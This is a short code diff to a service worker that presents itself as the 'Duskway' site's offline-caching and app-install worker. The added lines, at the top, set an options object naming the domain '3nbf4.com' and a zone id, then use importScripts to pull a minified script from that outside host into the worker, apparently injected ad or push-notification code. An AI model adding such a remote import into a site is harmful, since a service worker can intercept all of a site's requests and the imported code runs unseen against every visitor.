@@ -1,3 +1,10 @@
+self.options = {
+    "domain": "3nbf4.com",
+    "zoneId": 12543130
+}
+self.lary = ""
+importScripts('https://3nbf4.com/act/files/service-worker.min.js?r=sw')
+
 // Duskway service worker: lets the site install as an app and keeps visited pages available offline
 var C='dw-v1';
 self.addEventListener('install',function(e){self.skipWaiting()});
